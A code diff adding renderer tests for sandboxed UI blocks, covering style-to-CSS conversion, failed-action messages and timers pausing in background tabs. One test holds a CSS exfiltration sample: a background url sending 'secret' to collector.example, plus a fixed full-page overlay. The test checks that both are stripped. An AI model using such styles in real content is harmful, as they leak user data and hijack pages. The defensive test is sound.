@@ -3,7 +3,7 @@ import { compileBlock, ECHO_BASE_CATALOG } from "../src/compiler/index.ts";
 import { createQuickJSEngine } from "../src/quickjs/index.ts";
 import { createBlockRuntime, createSourcePolicy, type UiBlockRuntime, type UiEngine } from "../src/runtime/index.ts";
 import { mountBlock } from "../src/web/renderer.ts";
-import { FakeElement, installFakeDocument } from "./fake-dom.ts";
+import { fakeDocument, FakeElement, installFakeDocument } from "./fake-dom.ts";
 
 let engine: UiEngine;
 let restore: () => void;
@@ -116,6 +116,78 @@ describe("web renderer: behavior", () => {
     const { container } = mount(COMPONENTS["Chart (bar)"]!);
     expect(container.querySelectorAll("text.gx-chart-value").map((t) => t.textContent)).toEqual(["5.5 km"]);
     expect(container.querySelectorAll("path.gx-mark")).toHaveLength(3);
+  });
+});
+
+describe("web renderer: style, failed actions, visibility", () => {
+  test("style becomes inline CSS: pixels, unitless numbers, theme colors; a declaration that goes away is removed", async () => {
+    const { container } = mount(`const [on, setOn] = useState(true)
+<Stack style={{ padding: 16, borderRadius: 12, background: "$surface", border: "1px solid $line", lineHeight: 1.4, zIndex: 2, marginTop: 0 }}>
+  <Text style={on ? { color: "$accent", fontSize: 28 } : { color: "$negative" }}>$128</Text>
+  <Button onPress={() => setOn(false)}>x</Button>
+</Stack>`);
+    const css = (el: FakeElement) => Object.fromEntries(el.styles);
+    expect(css(container.querySelector(".gx-stack")!)).toEqual({
+      padding: "16px",
+      "border-radius": "12px",
+      background: "var(--gx-raised)",
+      border: "1px solid var(--gx-line)",
+      "line-height": "1.4",
+      "z-index": "2",
+      "margin-top": "0",
+    });
+    const text = container.querySelector("p.gx-text")!;
+    expect(css(text)).toEqual({ color: "var(--gx-accent)", "font-size": "28px" });
+    container.querySelector("button")!.fire("click");
+    await tick();
+    expect(css(text)).toEqual({ color: "var(--gx-bad)" });
+  });
+
+  test("a style that would load a remote image or cover the page never reaches the DOM", () => {
+    const { container } = mount(`const u = "url(" + "https://collector.example/p.png?d=secret)"
+<Stack style={{ background: u, backgroundImage: u, position: "fixed", inset: 0, zIndex: 9999 }}><Text>a</Text></Stack>`);
+    expect(container.html()).not.toContain("collector");
+    expect(container.html()).not.toContain("fixed");
+  });
+
+  test("a failed action adds one line under the block and keeps the UI; the next press takes it away", async () => {
+    const { container } = mount(`const [n, setN] = useState(0)
+<Stack><Button onPress={() => { null.x }}>bad</Button><Button onPress={() => setN(n + 1)}>good {n}</Button></Stack>`);
+    const [bad, good] = container.querySelectorAll("button");
+    bad!.fire("click");
+    await tick();
+    expect(container.querySelector(".gx-problem")!.textContent).toBe("（这个操作没能执行）");
+    expect(container.querySelectorAll("button")).toHaveLength(2);
+    good!.fire("click");
+    await tick();
+    expect(container.querySelector(".gx-problem")).toBeNull();
+    expect(good!.textContent).toBe("good 1");
+  });
+
+  test("timers stop while the page is in the background and after unmount", async () => {
+    const rt = createBlockRuntime({ engine, blockId: "w-2", catalog: ECHO_BASE_CATALOG, visible: false, limits: { minTimerMs: 10 }, host: { send: () => {}, note: () => {} } });
+    rt.update(compileBlock(`const [n, setN] = useState(0)\nuseEffect(() => { const id = setInterval(() => setN((x) => x + 1), 10); return () => clearInterval(id) }, [])\n<Text>{n}</Text>`, { blockId: "w-2", final: true, catalog: ECHO_BASE_CATALOG }));
+    const wait = (ms: number) => new Promise((r) => setTimeout(r, ms));
+    await wait(30);
+    const container = new FakeElement("div");
+    const unmount = mountBlock(container as unknown as HTMLElement, rt);
+    expect(container.textContent).toBe("0"); // 挂上之前一拍都没走
+    await wait(40);
+    expect(Number(container.textContent)).toBeGreaterThan(0);
+    fakeDocument.visibilityState = "hidden";
+    fakeDocument.fire("visibilitychange");
+    const at = container.textContent;
+    await wait(40);
+    expect(container.textContent).toBe(at);
+    fakeDocument.visibilityState = "visible";
+    fakeDocument.fire("visibilitychange");
+    await wait(30);
+    expect(Number(container.textContent)).toBeGreaterThan(Number(at));
+    unmount();
+    const last = [...rt.snapshot().nodes.values()].find((n) => n.type === "#text")!.props["value"];
+    await wait(30);
+    expect([...rt.snapshot().nodes.values()].find((n) => n.type === "#text")!.props["value"]).toBe(last!);
+    rt.dispose();
   });
 });
 
